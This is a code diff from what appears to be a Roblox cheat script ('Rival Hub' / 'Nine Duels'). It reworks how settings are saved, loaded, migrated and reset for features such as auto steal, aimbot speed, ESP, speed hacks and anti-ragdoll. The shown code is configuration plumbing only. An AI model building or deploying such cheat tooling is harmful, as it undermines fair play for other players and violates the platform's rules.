+        softCarryRadius = MVPVenixCarry.softStealRadius,
+        uiEffects = MVPUI.effects,
+        mobileButtonsLocked = mobileButtonsLocked,
+        mobileButtonsEnabled = mobileButtonsEnabled,
+        mobileButtonMode = mobileButtonMode,
+        backgroundButtonsEnabled = backgroundButtonsEnabled,
+        batV2 = _G.__RivalHubIsBatV2 and _G.__RivalHubIsBatV2() or false,
     }
     if main then
-        local basePos = mainOriginalPosition or main.Position
+        local basePos = _G.__RivalHubMainOriginalPos or main.Position
         config.mainPosition = {
             XScale = basePos.X.Scale,
             XOffset = basePos.X.Offset,
@@ -5261,12 +7229,10 @@ function buildConfigTable()
         config.progressBarPos = {XScale = pbFrame.Position.X.Scale, XOffset = pbFrame.Position.X.Offset, YScale = pbFrame.Position.Y.Scale, YOffset = pbFrame.Position.Y.Offset}
     end
     if MobilePanel then
+        config.mobilePanelPos = {XScale = 0, XOffset = 10, YScale = 0, YOffset = 0}
         for _, btn in ipairs(MobilePanel:GetChildren()) do
             if btn:IsA("TextButton") then
-                savedButtonPositions[btn.Name] = {
-                    X = btn.Position.X.Offset, Y = btn.Position.Y.Offset,
-                    XScale = btn.Position.X.Scale, YScale = btn.Position.Y.Scale,
-                }
+                savedButtonPositions[btn.Name] = {X = btn.Position.X.Offset, Y = btn.Position.Y.Offset}
             end
         end
         config.mobileButtonPositions = savedButtonPositions
@@ -5274,216 +7240,391 @@ function buildConfigTable()
     return config
 end
 
-local function writeSettingsNow()
-    local _, writeFn = resolveORSFileApi()
-    if not writeFn then return false end
-    local built, config = pcall(buildConfigTable)
-    if not built then return false end
-    config.userId = LP.UserId
-    local encodedOk, json = pcall(function() return HS:JSONEncode(config) end)
-    if not encodedOk then return false end
-    if json == _lastSavedJSON then return true end
-    local ok = pcall(function() writeFn(CONFIG_FILE, json) end)
-    if ok then _lastSavedJSON = json end
-    return ok
-end
-
-local function refreshSavedValueOutlines()
-    if not gui then return end
-    pcall(function()
-        for _, obj in ipairs(gui:GetDescendants()) do
-            if obj:IsA("TextBox") or (obj:IsA("TextLabel") and obj.Text:match("^%s*[-+]?%d[%d%.]*%s*$")) then
-                obj.TextColor3 = Color3.fromRGB(255, 255, 255)
-                obj.TextStrokeColor3 = Color3.fromRGB(180, 180, 180)
-                obj.TextStrokeTransparency = 0.05
-                local outline = obj:FindFirstChildOfClass("UIStroke")
-                if obj:IsA("TextBox") and outline then
-                    outline.Color = Color3.fromRGB(160, 160, 160)
-                    outline.Transparency = 0.15
-                    outline.Thickness = 1.4
-                end
-            end
+local function scheduleRivalHubSave(delaySeconds)
+    if _rivalHubSaveState.queued then return end
+    _rivalHubSaveState.queued = true
+    task.delay(delaySeconds or 0.25, function()
+        _rivalHubSaveState.queued = false
+        if _G.RivalHubRunning and not _isResetting and not _isLoading then
+            pcall(saveAllSettings, true)
         end
     end)
 end
 
 function saveAllSettings(force)
     if _isResetting or _isLoading then return true end
-    if force then
-        local result = writeSettingsNow()
-        task.defer(refreshSavedValueOutlines)
-        return result
+    -- Do not overwrite disk with defaults before first load finishes
+    if not _bootComplete and not force then return true end
+
+    local config = buildConfigTable()
+    config.configVersion = 2
+    config.userId = LP.UserId
+    local encodedOk, canonicalJSON = pcall(function() return HS:JSONEncode(config) end)
+    if not encodedOk then
+        warn("[Nine Duels Save] Could not encode settings.")
+        return false
     end
-    if _saveQueued then return true end
-    _saveQueued = true
-    task.delay(0.6, function()
-        _saveQueued = false
-        if not (_isResetting or _isLoading) then
-            writeSettingsNow()
-            task.defer(refreshSavedValueOutlines)
+    if not force and canonicalJSON == _lastSavedJSON and not _rivalHubSaveState.dirty then
+        return true
+    end
+    _rivalHubSaveState.dirty = true
+
+    if _rivalHubSaveState.writing then
+        scheduleRivalHubSave(0.35)
+        return true
+    end
+    if not force and _tick() - _rivalHubSaveState.lastAt < 0.2 then
+        scheduleRivalHubSave(0.35)
+        return true
+    end
+
+    local readFn, writeFn = resolveRivalHubFileApi()
+    if not writeFn then
+        warn("[Nine Duels Save] writefile no disponible en este executor.")
+        scheduleRivalHubSave(1.5)
+        return false
+    end
+
+    _rivalHubSaveState.writing = true
+    _rivalHubSaveState.revision = _rivalHubSaveState.revision + 1
+    local writeConfig = config
+    writeConfig.revision = _rivalHubSaveState.revision
+    writeConfig.savedAt = os.time()
+    local jsonOk, json = pcall(function() return HS:JSONEncode(writeConfig) end)
+    if not jsonOk or type(json) ~= "string" then
+        _rivalHubSaveState.writing = false
+        warn("[Nine Duels Save] JSON encode failed")
+        return false
+    end
+
+    local ok = false
+    local lastErr = nil
+    for attempt = 1, 4 do
+        local attemptOk, err = pcall(function()
+            -- Soft backup (ignore failures)
+            if readFn and rivalHubFileExists(CONFIG_FILE) then
+                local previous = readFn(CONFIG_FILE)
+                if type(previous) == "string" and #previous > 2 then
+                    pcall(writeFn, CONFIG_FILE .. ".backup", previous)
+                end
+            end
+            writeFn(CONFIG_FILE, json)
+            -- Soft verify: accept if file can be decoded, even if whitespace differs
+            if readFn then
+                local readBack = readFn(CONFIG_FILE)
+                if type(readBack) ~= "string" or #readBack < 2 then
+                    error("empty readback")
+                end
+                local dec = HS:JSONDecode(readBack)
+                if type(dec) ~= "table" then error("invalid json readback") end
+            end
+        end)
+        if attemptOk then
+            ok = true
+            break
         end
+        lastErr = err
+        task.wait(0.12 * attempt)
+    end
+
+    _rivalHubSaveState.writing = false
+    if ok then
+        _rivalHubSaveState.lastAt = _tick()
+        _rivalHubSaveState.retryCount = 0
+        _lastSavedJSON = canonicalJSON
+        _rivalHubSaveState.dirty = false
+    else
+        _rivalHubSaveState.retryCount = _rivalHubSaveState.retryCount + 1
+        warn("[Nine Duels Save] Fallo al guardar: " .. tostring(lastErr))
+        scheduleRivalHubSave(math.min(3, 0.6 * _rivalHubSaveState.retryCount))
+    end
+    return ok
+end
+
+task.spawn(function()
+    task.wait(6)
+    while _G.RivalHubRunning do
+        task.wait(3)
+        if _bootComplete and gui and main and not _isLoading and not _isResetting then
+            pcall(saveAllSettings, true)
+        end
+    end
+end)
+pcall(function()
+    game:BindToClose(function()
+        pcall(saveAllSettings, true)
     end)
-    return true
+end)
+
+do
+    local readFn, writeFn = resolveRivalHubFileApi()
+    if readFn and writeFn then
+        local legacyPaths = {"MVP.json"}
+
+        local okNew, _ = pcall(readFn, CONFIG_FILE)
+        if not okNew then
+            for _, oldPath in ipairs(legacyPaths) do
+                local okOld, old = pcall(readFn, oldPath)
+                if okOld and type(old) == "string" and #old > 0 then
+                    pcall(writeFn, CONFIG_FILE, old)
+                    warn("[Rival Hub] Config migrada de " .. oldPath .. " a " .. CONFIG_FILE)
+                    break
+                end
+            end
+        end
+    end
 end
 
 function loadAllSettings()
-    local readFn = resolveORSFileApi()
-    if not readFn or not orsFileExists(CONFIG_FILE) then return false end
-    local success, data = pcall(function() return HS:JSONDecode(readFn(CONFIG_FILE)) end)
-    if not success or not data then return false end
+    local data, fromPath = rivalHubReadConfig()
+    if type(data) ~= "table" then
+        warn("[Nine Duels] No se encontró config guardada.")
+        return false
+    end
+    -- Copy migrated legacy file into the current CONFIG_FILE name
+    if fromPath and fromPath ~= CONFIG_FILE then
+        local _, writeFn = resolveRivalHubFileApi()
+        if writeFn then
+            local okEnc, payload = pcall(function() return HS:JSONEncode(data) end)
+            if okEnc then pcall(writeFn, CONFIG_FILE, payload) end
+        end
+        warn("[Nine Duels] Config cargada desde " .. tostring(fromPath))
+    end
     _isLoading = true
-    CONFIG.AUTO_STEAL_ENABLED = data.autoStealEnabled == true
-    antiRagdollMode = data.antiRagdollMode == "on" and "on" or "off"
-    antiDieEnabled = data.antiDieEnabled == true
-    medusaCounterEnabled = data.medusaCounterEnabled == true
-    batCounterEnabled = data.batCounterEnabled == true
-    infJumpEnabled = data.infJumpEnabled == true
-    autoSwingEnabled = data.autoSwingEnabled == true
-    laggerToggled = data.laggerToggled == true
-    laggerCarryToggled = data.laggerCarryToggled == true
-    speedMode = data.speedMode == true
-    autoBatEnabled = false
-    autoLeftEnabled = false
-    autoRightEnabled = false
-    bodyLockEnabled = data.bodyLockEnabled == true
-    unwalkEnabled = data.unwalkEnabled == true
-    dropMode = data.dropMode == 2 and 2 or 1
-    AIMBOT_SPEED = _clamp(tonumber(data.aimbotSpeed) or AIMBOT_SPEED, 8, 120)
-    bodyLockRange = _clamp(tonumber(data.bodyLockRange) or bodyLockRange, 5, 200)
-    if batAimbotSpeedBox then batAimbotSpeedBox.Text = tostring(AIMBOT_SPEED) end
-    if bodyLockRangeBox then bodyLockRangeBox.Text = tostring(bodyLockRange) end
-    NS = data.normalSpeed or NS
-    CS = data.carrySpeed or CS
-    LAGGER_SPEED = data.laggerSpeed1 or LAGGER_SPEED
-    LAGGER_CARRY_SPEED = data.laggerSpeed2 or LAGGER_CARRY_SPEED
-    CONFIG.STEAL_RANGE = data.stealRadius or CONFIG.STEAL_RANGE
-    if radInput then radInput.Text = tostring(CONFIG.STEAL_RANGE) end
-    if progressRadiusLabel then progressRadiusLabel.Text = "Radius: " .. tostring(CONFIG.STEAL_RANGE) end
-    uiLocked = data.lockUI == true
-    antiLagEnabled = data.antiLag or false
-    potatoGraphicsEnabled = data.potatoGraphics == true
-    refreshSpeedModeLabel()
-    uiScaleValue = _clamp(tonumber(data.uiScale) or 90, 50, 150)
-    autoStealScaleValue = _clamp(tonumber(data.autoStealScale) or 100, 50, 200)
-    if pbFrame and pbFrame:FindFirstChild("AutoStealUIScale") then pbFrame.AutoStealUIScale.Scale = autoStealScaleValue / 100 end
-    if mainUIScale then mainUIScale.Scale = uiScaleValue / 100 end
-    espEnabled = data.espEnabled == true
-    espBoxEnabled = data.espBoxEnabled == true
-    espLineEnabled = data.espLineEnabled == true
-    pcall(toggleESP, espEnabled)
-    pcall(toggleESPBox, espBoxEnabled)
-    hideButtonsEnabled = data.hideButtons or false
 
-    currentColorTheme = COLOR_THEMES[data.themeColor] and data.themeColor or "Silver"
-    selectedColor = COLOR_THEMES[currentColorTheme]
+    local function num(v, fallback)
+        local n = tonumber(v)
+        if n == nil or n ~= n or n == math.huge or n == -math.huge then
+            return fallback
+        end
+        return n
+    end
+    local function boolOr(v, fallback)
+        if v == nil then return fallback end
+        return v == true
+    end
+
+    NS                  = num(data.normalSpeed,       NS)
+    CS                  = num(data.carrySpeed,        CS)
+    LAGGER_SPEED        = num(data.laggerSpeed1,      LAGGER_SPEED)
+    LAGGER_CARRY_SPEED  = num(data.laggerSpeed2,      LAGGER_CARRY_SPEED)
+    CONFIG.STEAL_RANGE  = num(data.stealRadius,       CONFIG.STEAL_RANGE)
+    CONFIG.HOLD_MIN     = num(data.holdMin,           CONFIG.HOLD_MIN)
+    CONFIG.HOLD_MAX     = num(data.holdMax,           CONFIG.HOLD_MAX)
+    CONFIG.ENTRY_DELAY  = num(data.entryDelay,        CONFIG.ENTRY_DELAY)
+    CONFIG.COOLDOWN     = num(data.cooldown,          CONFIG.COOLDOWN)
+    CONFIG.PRIME_RANGE  = num(data.primeRange,        CONFIG.PRIME_RANGE)
+
+    if radInput then radInput.Text = tostring(CONFIG.STEAL_RANGE) end
+
+    if num(data.configVersion, 1) >= 2 and data.lockUI ~= nil then
+        uiLocked = boolOr(data.lockUI, false)
+    else
+        uiLocked = false
+    end
+    mobileButtonsLocked = uiLocked
+
+    if data.antiRagdollMode then
+        antiRagdollMode = tostring(data.antiRagdollMode)
+    else
+        antiRagdollMode = data.antiRagdoll and "v2" or "off"
+    end
+    antiDieEnabled = boolOr(data.antiDieEnabled, false)
+    antiBatEnabled = boolOr(data.antiBat, false)
+    antiFlingEnabled = boolOr(data.antiFling, false)
+    CONFIG.AUTO_STEAL_ENABLED = boolOr(data.autoSteal, false)
+    autoBatEnabled = boolOr(data.autoBat, false)
+    autoLeftEnabled = boolOr(data.autoLeft, false)
+    autoRightEnabled = boolOr(data.autoRight, false)
+    setAutoStealMode(data.autoStealMode or "75")
+    autoTpHeight = math.clamp(tonumber(data.autoTpHeight) or 20, 0, 500)
+    autoTpDownEnabled = data.autoTpDown == true
+    useVenixCarryEngine = boolOr(data.useVenixCarryEngine, false)
+    MVPVenixCarry.softStealSpeed = _clamp(num(data.softCarrySpeed, 30), 1, 500)
+    MVPVenixCarry.softStealRadius = _clamp(num(data.softCarryRadius, 10), 1, 200)
+    MVPVenixCarry:setSoftStealEnabled(boolOr(data.softCarry, false))
+    MVPUI.effects = boolOr(data.uiEffects, true)
+    mobileButtonsLocked = uiLocked or boolOr(data.mobileButtonsLocked, false)
+    mobileButtonsEnabled = data.mobileButtonsEnabled ~= false
+    mobileButtonMode = data.mobileButtonMode == "MOBILE" and "MOBILE" or "PC"
+    backgroundButtonsEnabled = data.backgroundButtonsEnabled == true
+    if _G.__RivalHubRefreshSpeedEngine then pcall(_G.__RivalHubRefreshSpeedEngine) end
+    InfiniteJump.mode = data.infiniteJumpMode == "manual" and "manual" or "hold"
+    InfiniteJump.enabled = boolOr(data.infiniteJumpEnabled, false)
+    medusaCounterEnabled = boolOr(data.medusaCounter, false)
+    batCounterEnabled = boolOr(data.batCounter, false)
+    batCounterV2Enabled = boolOr(data.batCounterV2, false)
+    unwalkEnabled = boolOr(data.unwalkEnabled, boolOr(data.unwalk, false))
+    antiLagEnabled = boolOr(data.antiLag, false)
+    laggerToggled = boolOr(data.laggerToggled, false)
+    speedMode = boolOr(data.carryMode, false)
+    laggerCarryToggled = boolOr(data.laggerCarryToggled, false)
+    -- Startup speed rule:
+    -- always use Normal Speed (NS) unless Carry was left enabled (speedMode).
+    -- Carry mode uses Carry Speed (CS). Mutually exclusive with lagger modes.
+    if speedMode then
+        laggerToggled = false
+        laggerCarryToggled = false
+    elseif laggerCarryToggled then
+        speedMode = false
+        laggerToggled = false
+    elseif laggerToggled then
+        speedMode = false
+        laggerCarryToggled = false
+    else
+        speedMode = false
+        laggerToggled = false
+        laggerCarryToggled = false
+    end
+    if MVPVenixCarry then
+        pcall(function()
+            MVPVenixCarry.normalSpeed = NS
+            MVPVenixCarry.carrySpeed = CS
+            MVPVenixCarry.laggerSpeed = LAGGER_SPEED
+            MVPVenixCarry.laggerCarrySpeed = LAGGER_CARRY_SPEED
+            MVPVenixCarry.speedToggled = speedMode == true
+            if laggerCarryToggled then
+                MVPVenixCarry:setLaggerMode(2)
+            elseif laggerToggled then
+                MVPVenixCarry:setLaggerMode(1)
+            else
+                MVPVenixCarry:setLaggerMode(0)
+            end
+        end)
+    end
+    uiScaleValue = _clamp(num(data.uiScale, 90), 50, 150)
+    if mainUIScale then mainUIScale.Scale = uiScaleValue / 100 end
+    if pbScale then pbScale.Scale = uiScaleValue / 100 end
+    espEnabled = boolOr(data.espEnabled, false)
+    espLineEnabled = boolOr(data.espLineEnabled, false)
+    if espEnabled then pcall(toggleESP, true) else pcall(toggleESP, false) end
+
+    vividGraphicsEnabled = boolOr(data.vividGraphics, false)
+    hideButtonsEnabled = boolOr(data.hideButtons, false)
+
+    TPBatState.enabled = false
+
+    currentColorTheme = COLOR_THEMES[data.themeColor] and data.themeColor or "Blue"
+    selectedColor = COLOR_THEMES[currentColorTheme] or COLOR_THEMES["Blue"]
     task.defer(function() updateAllUIThemeColors(selectedColor) end)
 
-    local savedSkyTheme = type(data.skyTheme) == "string" and data.skyTheme or "OFF"
-    local normalizedSkyTheme = nil
-    for _, option in ipairs(SKY_PRESETS_LIST) do
-        if option:lower() == savedSkyTheme:lower() then
-            normalizedSkyTheme = option
-            break
-        end
+    if data.rivalTitleTheme and RIVAL_TITLE_THEMES[data.rivalTitleTheme] then
+        task.defer(function() applyRivalTitleTheme(data.rivalTitleTheme) end)
     end
-    skyTheme = normalizedSkyTheme or "OFF"
-    if skyTheme ~= "OFF" then pcall(applyCustomSky, skyTheme) end
+
+    skyTheme = data.skyTheme or "Off"
+    if skyTheme ~= "Off" then pcall(applyCustomSky, skyTheme) end
     if skySelectorLabel then skySelectorLabel.Text = skyTheme end
     if data.animPack and ANIM_PACKS[data.animPack] then
         pcall(startAnimPack, data.animPack)
     else
-        currentAnimPack = "OFF"
+        currentAnimPack = "Off"
         stopAnimPack()
     end
     local function lk(e, d)
         if not d then return end
-        if d.kb and Enum.KeyCode[d.kb] then e.kb = Enum.KeyCode[d.kb] end
-        if d.gp and Enum.KeyCode[d.gp] then e.gp = Enum.KeyCode[d.gp] end
+        e.kb = d.kb and Enum.KeyCode[d.kb] or nil
+        e.gp = d.gp and Enum.KeyCode[d.gp] or nil
     end
     lk(KB.DropBrainrot, data.dropBrainrotKey)
     lk(KB.AutoLeft, data.autoLeftKey)
     lk(KB.AutoRight, data.autoRightKey)
     lk(KB.AutoBat, data.autoBatKey)
     lk(KB.TPFloor, data.tpFloorKey)
+    lk(KB.InstantReset, data.instantResetKey)
+    lk(KB.GuiHide, data.guiHideKey)
     lk(KB.CarryToggle, data.carryToggleKey)
     lk(KB.LaggerMode, data.laggerModeKey)
-    clearDuplicateKeybinds(KB.LaggerMode, "kb")
-    clearDuplicateKeybinds(KB.LaggerMode, "gp")
-    lk(KB.InstaReset, data.instaResetKey)
-    savedButtonPositions = {}
-    if data.mainPosition and main then
-        main.Position = UDim2.new(data.mainPosition.XScale or 0, data.mainPosition.XOffset or 20, data.mainPosition.YScale or 0, data.mainPosition.YOffset or 48)
+    lk(KB.BatV2, data.batV2Key)
+    lk(KB.Float, data.floatKey)
+    if data.mobileButtonPositions then savedButtonPositions = data.mobileButtonPositions end
+    if data.mobilePanelPos then savedMobilePanelPos = data.mobilePanelPos end
+    if data.mainPosition and main and type(data.mainPosition) == "table" then
+        main.Position = UDim2.new(
+            num(data.mainPosition.XScale, 0),
+            num(data.mainPosition.XOffset, 20),
+            num(data.mainPosition.YScale, 0),
+            num(data.mainPosition.YOffset, 2)
+        )
     end
-    if data.instaResetPos then instaResetFloatingPos = data.instaResetPos end
-    if data.progressBarPos then savedProgressBarPos = data.progressBarPos end
-    fovEnabled = data.fovEnabled == true
-    shinyModeEnabled = data.shinyModeEnabled == true
-    if autoSwingSetVisual then autoSwingSetVisual(autoSwingEnabled) end
-    floatingButtonScale = data.floatingButtonScale or 1
-    orsBackgroundIndex = _clamp(_floor(tonumber(data.orsBackgroundIndex) or 0), 0, #ORS_BACKGROUND_IMAGES)
-    orsBackgroundButtons = data.orsBackgroundButtons ~= false
-    orsMobileButtonsEnabled = data.orsMobileButtonsEnabled ~= false
-    local savedButtonType = data.orsButtonType
-    if savedButtonType == "Default" or savedButtonType == "Square" or savedButtonType == "Circle" then
-        orsButtonType = savedButtonType
+    if data.progressBarPos and type(data.progressBarPos) == "table" then
+        savedProgressBarPos = data.progressBarPos
+    end
+    if data.bodyLockEnabled ~= nil then
+        bodyLockEnabled = boolOr(data.bodyLockEnabled, false)
+        if bodyLockEnabled then
+            task.defer(function()
+                if bodyLockSetVisual then bodyLockSetVisual(true) end
+                startBodyLock()
+            end)
+        end
+    end
+    if data.bodyLockRange ~= nil then
+        bodyLockRange = _clamp(num(data.bodyLockRange, 20), 5, 200)
+        if bodyLockRangeBox then bodyLockRangeBox.Text = tostring(bodyLockRange) end
+    end
+    dropMode = num(data.dropMode, 1)
+    stretchEnabled = boolOr(data.stretchEnabled, false)
+    stretchFOV = num(data.stretchFOV, 120)
+    BAT_AIMBOT_SPEED = num(data.batAimbotSpeed, BAT_AIMBOT_SPEED)
+    BYPASS_AIMBOT_SPEED = BAT_AIMBOT_SPEED
+    if State then State.bypassBatSpeed = BYPASS_AIMBOT_SPEED end
+
+    backgroundIndex = _clamp(_floor(num(data.backgroundIndex, 1)), 1, #backgroundImages)
+    backgroundImageTransparency = 0
+
+    -- Restore the exact selected background (including OFF) from the saved file.
+    if data.backgroundMode == "None" then
+        backgroundMode = "None"
     else
-        orsButtonType = "Default"
+        local savedBackground = tonumber(string.match(tostring(data.backgroundMode or ""), "^Background%s+(%d+)$"))
+        backgroundIndex = _clamp(_floor(num(savedBackground, backgroundIndex)), 1, #backgroundImages)
+        backgroundMode = "Background " .. tostring(backgroundIndex)
     end
-    task.defer(function()
-        pcall(orsApplyBackground)
-        pcall(orsApplyButtonArtwork)
-        pcall(orsApplyButtonType)
-        pcall(orsApplyMobileButtons)
-    end)
-    if type(data.bodyType) == "string" then
-        local want = data.bodyType
-        local valid = false
-        for _, m in ipairs(BODY_TYPE_ORDER) do if m == want then valid = true; break end end
-        if valid then
-            bodyTypeValue = want
-            if bodyTypeSelectorLabel then bodyTypeSelectorLabel.Text = bodyTypeValue end
-            if want ~= "OFF" then
-                task.defer(function() pcall(setBodyType, want) end)
-            end
-        end
-    end
-    if type(data.cosmetic) == "string" then
-        for _, name in ipairs(COSMETIC_ORDER) do
-            if name == data.cosmetic then
-                cosmeticValue = name
-                if cosmeticSelectorLabel then cosmeticSelectorLabel.Text = name end
-                task.defer(function()
-                    pcall(applyCosmetic)
-                    local headlessOn = cosmeticValue == "Headless" or cosmeticValue == "Both"
-                    local korbloxOn = cosmeticValue == "Korblox" or cosmeticValue == "Both"
-                    if headlessSetVisual then headlessSetVisual(headlessOn) end
-                    if korbloxSetVisual then korbloxSetVisual(korbloxOn) end
-                end)
-                break
-            end
-        end
-    end
-    if type(data.cosmetic) ~= "string" then
+
+    floatingButtonScale = _clamp(num(data.floatingButtonScale, 1), 0.5, 2)
+
+    if type(data.outfitIndex) == "number"
+       and type(OUTFITS) == "table"
+       and #OUTFITS > 0
+       and data.outfitIndex >= 1
+       and data.outfitIndex <= #OUTFITS then
+        currentOutfitIndex = data.outfitIndex
         task.defer(function()
-            if headlessSetVisual then headlessSetVisual(false) end
-            if korbloxSetVisual then korbloxSetVisual(false) end
-        end)
-    end
-    if type(data.outfitIndex) == "number" then
-        currentOutfitIndex = math.clamp(math.floor(data.outfitIndex), 1, #OUTFITS)
-        task.defer(function()
-            if LP.Character then
-                pcall(function() applyOutfitByIndex(currentOutfitIndex) end)
-            end
-            if outfitSelectorLabel then
+            pcall(function() applyOutfitByIndex(currentOutfitIndex) end)
+            if outfitSelectorLabel and OUTFITS[currentOutfitIndex] then
                 outfitSelectorLabel.Text = OUTFITS[currentOutfitIndex].label
             end
         end)
+    end
+
+    if type(data.vx7AvatarIndex) == "number"
+       and data.vx7AvatarIndex >= 1
+       and data.vx7AvatarIndex <= #VX7A.labels - 1 then
+        local _vx7Saved = data.vx7AvatarIndex
+        task.defer(function()
+            task.wait(1.5)
+            pcall(VX7A.apply, _vx7Saved)
+        end)
+    end
+
+    if vividGraphicsEnabled then
+        task.defer(function() pcall(enableVividGraphics) end)
+    else
+        task.defer(function() pcall(disableVividGraphics) end)
     end
     if dropModeBtnRef then dropModeBtnRef.Text = dropMode == 1 and "Fling" or "Jump Drop" end
     refreshSpeedModeLabel()
     _lastSavedJSON = HS:JSONEncode(buildConfigTable())
     _isLoading = false
+
+    if data.batV2 == true and _G.__RivalHubStartBatV2 then
+        task.defer(function()
+            pcall(_G.__RivalHubStartBatV2)
+            if mobSetBatV2 then mobSetBatV2(true) end
+        end)
+    end
+
     return true
 end
 
@@ -5493,39 +7634,43 @@ function forceResetUI()
     if radInput then radInput.Text = tostring(CONFIG.STEAL_RANGE) end
     if laggerBox then laggerBox.Text = tostring(LAGGER_SPEED) end
     if lagger2Box then lagger2Box.Text = tostring(LAGGER_CARRY_SPEED) end
+    if batSpeedBox then batSpeedBox.Text = tostring(BYPASS_AIMBOT_SPEED) end
     if uiScaleBox then uiScaleBox.Text = tostring(uiScaleValue) end
-    if buttonScaleBox then buttonScaleBox.Text = tostring(_floor(floatingButtonScale * 100)) end
-    if setORSButtonsVisual then setORSButtonsVisual(orsMobileButtonsEnabled) end
-    if setORSBackgroundButtonsVisual then setORSBackgroundButtonsVisual(orsBackgroundButtons) end
-    if batAimbotSpeedBox then batAimbotSpeedBox.Text = tostring(AIMBOT_SPEED) end
     if dropModeBtnRef then dropModeBtnRef.Text = dropMode == 1 and "Fling" or "Jump Drop" end
     if bodyLockRangeBox then bodyLockRangeBox.Text = tostring(bodyLockRange) end
     local function safeSet(fn, val) if fn then fn(val) end end
     safeSet(autoBatSetVisual, false)
-    safeSet(autoSwingSetVisual, false)
     safeSet(autoLeftSetVisual, false)
     safeSet(autoRightSetVisual, false)
     safeSet(setBatCounterVisual, false)
+    safeSet(setBatCounterV2Visual, false)
     safeSet(setMedusaVisual, false)
     safeSet(setUnwalkVisual, false)
     safeSet(setAntiLagVisual, false)
-    safeSet(setPotatoVisual, false)
     safeSet(setLockUIVisual, false)
     safeSet(setInstaGrab, false)
     safeSet(setESPVIsual, false)
-    safeSet(setESPBoxVisual, false)
     safeSet(setESPLineVisual, false)
+    safeSet(setVividVisual, false)
     safeSet(setHideButtonsVisual, false)
     safeSet(bodyLockSetVisual, false)
     safeSet(setAntiDieVisual, false)
+    safeSet(setAntiBatVisual, false)
+    safeSet(setAntiFlingVisual, false)
     safeSet(setAntiRagVisual, false)
-    safeSet(setShinyVisual, false)
-    stopORSShiny()
-    infJumpEnabled = false
-    InfiniteJump.stop()
-    safeSet(setInfJumpVisual, false)
+    safeSet(infJumpSetVisual, false)
+    if autoStealModeBtn then autoStealModeBtn.Text = autoStealMode end
+    if MVPUI.motorLabel then MVPUI.motorLabel.Text = "Direct" end
+    if MVPUI.carrySetter then MVPUI.carrySetter(false) end
+    if MVPUI.effectsSetter then MVPUI.effectsSetter(MVPUI.effects) end
+    if MVPUI.lockButtonsSetter then MVPUI.lockButtonsSetter(false) end
+    applyBackgroundMode(backgroundMode)
+    if _G.__RivalHubRefreshSpeedEngine then pcall(_G.__RivalHubRefreshSpeedEngine) end
+    safeSet(mobSetBatV2, false)
+    if _G.__RivalHubStopBatV2 then pcall(_G.__RivalHubStopBatV2) end
+    disableVividGraphics()
     applyHideButtons(false)
-    if fovToggleSetter then fovToggleSetter(false) end
+    if _G.stretchToggleSetter then _G.stretchToggleSetter(false) end
     safeSet(mobSetAutoBat, false)
     safeSet(mobSetAutoLeft, false)
     safeSet(mobSetAutoRight, false)
@@ -5537,22 +7682,28 @@ function forceResetUI()
     refreshSpeedModeLabel()
     updateProgressBarVisibility()
     disableAntiLag()
+    if stopAntiBat then stopAntiBat() end
+    if stopAntiFling then stopAntiFling() end
     if stopESPLine then stopESPLine() end
-    skyTheme = "OFF"
-    pcall(applyCustomSky, "OFF")
-    if skySelectorLabel then skySelectorLabel.Text = "OFF" end
+    skyTheme = "Off"
+    pcall(applyCustomSky, "Off")
+    if skySelectorLabel then skySelectorLabel.Text = "Off" end
     if antiDieEnabled then
         AntiDieModule.stop()
         antiDieEnabled = false
     end
     for _, ref in ipairs(keyButtonRefs) do
         local entry = ref.entry
-        local label = getKeybindDisplayName(entry)
+        local label = (entry.gp and entry.gp.Name) or (entry.kb and entry.kb.Name) or "None"
         ref.btn.Text = label
     end
-    currentColorTheme = "Silver"
-    selectedColor = COLOR_THEMES["Silver"]
+    currentColorTheme = "Blue"
+    selectedColor = COLOR_THEMES["Blue"]
     updateAllUIThemeColors(selectedColor)
+    if miniBtn then
+        local stroke = miniBtn:FindFirstChildOfClass("UIStroke")
+        if stroke then stroke.Color = Color3.fromRGB(42, 43, 47) end
+    end
     if MobilePanel then
         for _, btn in ipairs(MobilePanel:GetChildren()) do
             if btn:IsA("TextButton") then
@@ -5578,61 +7729,83 @@ function resetFloatingPositions()
         end
     end
     if pbFrame then
-        pbFrame.Position = UDim2.new(0.5, 0, 1, -24)
+        pbFrame.Position = UDim2.new(1, -278, 0, 16)
         savedProgressBarPos = nil
     end
+    savedMobilePanelPos = nil
+    if MVPUI.fit then MVPUI.fit() end
 end
 
 function resetToFactoryDefaults()
     _isResetting = true
-    local ok = pcall(function()
+    local ok, err = pcall(function()
         stopAutoSteal()
         stopBatCounter()
+        if stopBatCounterV2 then stopBatCounterV2() end
         stopMedusaCounter()
-        if AntiRagdoll.Enabled then stopAntiRagdoll() end
+        if AntiRagdollV2.Enabled then stopAntiRagdollV2() end
         if antiDieEnabled then AntiDieModule.stop() end
+        if antiBatEnabled and stopAntiBat then stopAntiBat() end
+        if antiFlingEnabled and stopAntiFling then stopAntiFling() end
+        if _G.__RivalHubStopBatV2 then pcall(_G.__RivalHubStopBatV2) end
         stopUnwalk()
+        InfiniteJump.stop()
+        InfiniteJump.setMode("hold")
         disableAutoBat()
         stopBodyLock()
         if espEnabled then toggleESP(false) end
         if espLineEnabled and stopESPLine then stopESPLine() end
-        disableFov()
-        stopORSShiny()
-        InfiniteJump.stop()
+        if stretchEnabled then disableStretch() end
         if antiLagEnabled then disableAntiLag() end
+        if vividGraphicsEnabled then disableVividGraphics() end
         if hideButtonsEnabled then applyHideButtons(false) end
         if dropActive then stopDropBrainrot() end
-        skyTheme = "OFF"
-        pcall(applyCustomSky, "OFF")
-        if skySelectorLabel then skySelectorLabel.Text = "OFF" end
+        skyTheme = "Off"
+        pcall(applyCustomSky, "Off")
+        if skySelectorLabel then skySelectorLabel.Text = "Off" end
         if antiDieEnabled then AntiDieModule.stop(); antiDieEnabled = false end
         NS = 60; CS = 29; LAGGER_SPEED = 15; LAGGER_CARRY_SPEED = 24.5
         CONFIG.STEAL_RANGE = 61
+        CONFIG.HOLD_MIN = 0.05
+        CONFIG.HOLD_MAX = 0.15
+        CONFIG.ENTRY_DELAY = 0.1
+        CONFIG.COOLDOWN = 0.2
+        CONFIG.PRIME_RANGE = 60
         speedMode = false; laggerToggled = false; laggerCarryToggled = false
-        refreshSpeedModeLabel()
         antiRagdollMode = "off"; antiDieEnabled = false
-        medusaCounterEnabled = false; batCounterEnabled = false
+        antiBatEnabled = false
+        antiFlingEnabled = false
+        medusaCounterEnabled = false; batCounterEnabled = false; batCounterV2Enabled = false
         autoBatEnabled = false; autoLeftEnabled = false; autoRightEnabled = false
-        autoSwingEnabled = false
